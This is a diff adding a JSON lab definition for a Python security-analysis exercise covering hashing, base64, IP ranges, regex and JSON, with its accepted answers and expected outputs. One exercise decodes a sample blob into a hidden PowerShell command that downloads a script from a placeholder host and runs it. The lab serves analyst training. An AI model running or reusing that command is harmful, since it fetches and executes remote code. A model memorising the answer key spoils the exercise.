@@ -1,0 +1,160 @@
+{
+  "$schema": "../schema/lab.schema.json",
+  "schema": "sparkquill.lab/1",
+  "id": "python-security-toolkit",
+  "title": "Python: the analyst's standard library",
+  "description": "Hash, decode, parse and extract with hashlib, base64, ipaddress, re and json. No pip install needed.",
+  "tags": [
+    "python",
+    "repl",
+    "security",
+    "code"
+  ],
+  "platform": "any",
+  "shell": "python",
+  "difficulty": "advanced",
+  "timeLimit": 600,
+  "briefing": "Python's standard library covers most quick analysis jobs. Five modules to know:\n- hashlib: hashlib.sha256(b'bytes').hexdigest()\n- base64: base64.b64decode('...') returns bytes (attackers love base64 in PowerShell -enc)\n- ipaddress: ip_network('198.51.100.0/29').hosts(), ip_address(x) in ip_network(y)\n- re: re.findall(pattern, text) returns every match\n- json: json.loads(text) turns JSON text into dicts and lists\n\nAlready defined:\n  blob  = 'cG93ZXJzaGVsbCAtbm9wIC13IGhpZGRlbiAtYyBpd3IgaHR0cDovLzE5OC41MS4xMDAuMjMvYS5wczF8aWV4'\n  log   = three sshd lines (type log to see them)\n  event = '{\"user\": \"deploy\", \"src\": \"203.0.113.77\", \"action\": \"login\", \"ok\": true}'\n\nUse raw strings for regular expressions: r'\\d+'.",
+  "objectives": [
+    {
+      "id": "import",
+      "task": "Import hashlib, base64, re, ipaddress and json (one line is fine).",
+      "hint": "import hashlib, base64, re, ipaddress, json",
+      "accept": [
+        "import\\s+(?=.*\\bhashlib\\b)(?=.*\\bbase64\\b)(?=.*\\bre\\b)(?=.*\\bipaddress\\b)(?=.*\\bjson\\b)[a-z0-9_ ,]+"
+      ],
+      "match": "regex",
+      "caseSensitive": true,
+      "explanation": "One import line can load several modules, separated by commas."
+    },
+    {
+      "id": "hash",
+      "task": "Get the SHA-256 hex digest of the bytes b'password'.",
+      "hint": "hashlib.sha256(b'password').hexdigest()",
+      "accept": [
+        "hashlib.sha256(b'password').hexdigest()",
+        "hashlib.sha256(b\"password\").hexdigest()"
+      ],
+      "match": "code",
+      "output": "'5e884898da28047151d0e56f8dc6292773603d0d6aabbdd62a11ef721d1542d8'",
+      "explanation": "Hash functions take bytes, not str. Use b'...' or 'text'.encode(). This hash is in every wordlist, which is why unsalted hashes are weak."
+    },
+    {
+      "id": "b64",
+      "task": "Decode the base64 in blob to see what it hides.",
+      "hint": "base64.b64decode(blob)",
+      "accept": [
+        "base64.b64decode(blob)",
+        "base64.b64decode(blob).decode()",
+        "base64.b64decode(blob).decode('utf-8')"
+      ],
+      "match": "code",
+      "output": "b'powershell -nop -w hidden -c iwr http://198.51.100.23/a.ps1|iex'",
+      "explanation": "A hidden PowerShell window that downloads a script and runs it with iex (Invoke-Expression)."
+    },
+    {
+      "id": "hosts",
+      "task": "List the usable host addresses in 198.51.100.0/29.",
+      "hint": "list(ipaddress.ip_network('198.51.100.0/29').hosts())",
+      "accept": [
+        "list(ipaddress.ip_network('198.51.100.0/29').hosts())",
+        "list(ipaddress.ip_network(\"198.51.100.0/29\").hosts())"
+      ],
+      "match": "code",
+      "output": "[IPv4Address('198.51.100.1'), IPv4Address('198.51.100.2'), IPv4Address('198.51.100.3'), IPv4Address('198.51.100.4'), IPv4Address('198.51.100.5'), IPv4Address('198.51.100.6')]",
+      "explanation": "A /29 has 8 addresses; hosts() leaves out the network and broadcast addresses."
+    },
+    {
+      "id": "inside",
+      "task": "Check whether 10.0.8.15 is inside 10.0.0.0/8.",
+      "hint": "ipaddress.ip_address('10.0.8.15') in ipaddress.ip_network('10.0.0.0/8')",
+      "accept": [
+        "ipaddress.ip_address('10.0.8.15') in ipaddress.ip_network('10.0.0.0/8')",
+        "ipaddress.ip_address(\"10.0.8.15\") in ipaddress.ip_network(\"10.0.0.0/8\")",
+        "ipaddress.ip_address('10.0.8.15').is_private"
+      ],
+      "match": "code",
+      "output": "True"
+    },
+    {
+      "id": "regex",
+      "task": "Find every IPv4 address in log with a regular expression.",
+      "hint": "re.findall(r'\\d+\\.\\d+\\.\\d+\\.\\d+', log)",
+      "accept": [
+        "re\\.findall\\(\\s*r?(['\\\"]).*\\\\d.*\\1\\s*,\\s*log\\s*\\)"
+      ],
+      "match": "regex",
+      "caseSensitive": true,
+      "output": "['203.0.113.77', '198.51.100.9', '203.0.113.77']",
+      "explanation": "Any pattern that matches dotted numbers is accepted here. \\d+\\.\\d+\\.\\d+\\.\\d+ is quick; it also matches 999.1.1.1, so validate with ipaddress if it matters."
+    },
+    {
+      "id": "json",
+      "task": "Parse event as JSON and read the user field.",
+      "hint": "json.loads(event)['user']",
+      "accept": [
+        "json.loads(event)['user']",
+        "json.loads(event)[\"user\"]",
+        "json.loads(event).get('user')",
+        "json.loads(event).get(\"user\")"
+      ],
+      "match": "code",
+      "output": "'deploy'",
+      "explanation": "JSON true becomes Python True, null becomes None, objects become dicts."
+    }
+  ],
+  "commands": [
+    {
+      "accept": [
+        "blob"
+      ],
+      "match": "code",
+      "output": "'cG93ZXJzaGVsbCAtbm9wIC13IGhpZGRlbiAtYyBpd3IgaHR0cDovLzE5OC41MS4xMDAuMjMvYS5wczF8aWV4'"
+    },
+    {
+      "accept": [
+        "log",
+        "print(log)"
+      ],
+      "match": "code",
+      "output": "Dec 20 03:11:02 sshd: Failed password for deploy from 203.0.113.77\nDec 20 03:12:40 sshd: Failed password for admin from 198.51.100.9\nDec 20 03:14:09 sshd: Accepted password for deploy from 203.0.113.77"
+    },
+    {
+      "accept": [
+        "event"
+      ],
+      "match": "code",
+      "output": "'{\"user\": \"deploy\", \"src\": \"203.0.113.77\", \"action\": \"login\", \"ok\": true}'"
+    },
+    {
+      "accept": [
+        "json.loads(event)"
+      ],
+      "match": "code",
+      "output": "{'user': 'deploy', 'src': '203.0.113.77', 'action': 'login', 'ok': True}"
+    },
+    {
+      "accept": [
+        "hashlib.md5(b'password').hexdigest()",
+        "hashlib.md5(b\"password\").hexdigest()"
+      ],
+      "match": "code",
+      "output": "'5f4dcc3b5aa765d61d8327deb882cf99'"
+    },
+    {
+      "accept": [
+        "hashlib.sha256('password').hexdigest()",
+        "hashlib.sha256(\"password\").hexdigest()"
+      ],
+      "match": "code",
+      "output": "Traceback (most recent call last):\n  File \"<stdin>\", line 1, in <module>\nTypeError: Strings must be encoded before hashing"
+    },
+    {
+      "accept": [
+        "ipaddress.ip_network('198.51.100.0/29').num_addresses"
+      ],
+      "match": "code",
+      "output": "8"
+    }
+  ]
+}
